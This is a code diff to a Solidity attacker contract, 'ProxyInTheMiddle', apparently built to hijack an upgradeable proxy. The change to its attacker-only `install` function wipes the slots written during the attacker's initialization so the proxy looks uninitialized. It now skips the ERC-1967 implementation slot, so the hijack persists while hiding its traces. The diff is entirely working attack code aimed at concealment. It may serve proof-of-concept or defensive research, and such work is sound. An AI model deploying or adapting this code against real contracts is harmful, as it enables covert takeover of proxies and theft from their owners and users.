@@ -43,11 +43,14 @@ contract ProxyInTheMiddle {
     }
 
     /// @notice The call of the attacker's upgrade. It records `legitimate_`, and clears `initializationMarks`, the
-    ///         slots the attacker's initialization wrote, so the proxy reads as never initialized.
+    ///         slots the attacker's initialization wrote, so the proxy reads as never initialized. The implementation
+    ///         slot, which the initializer of a one-off contract writes too, keeps this contract.
     function install(address legitimate_, bytes32[] calldata initializationMarks) external onlyAttacker {
         StorageSlot.getAddressSlot(_LEGITIMATE_SLOT).value = legitimate_;
         for (uint256 i = 0; i < initializationMarks.length; ++i) {
-            StorageSlot.getBytes32Slot(initializationMarks[i]).value = bytes32(0);
+            if (initializationMarks[i] != ERC1967Utils.IMPLEMENTATION_SLOT) {
+                StorageSlot.getBytes32Slot(initializationMarks[i]).value = bytes32(0);
+            }
         }
     }
 
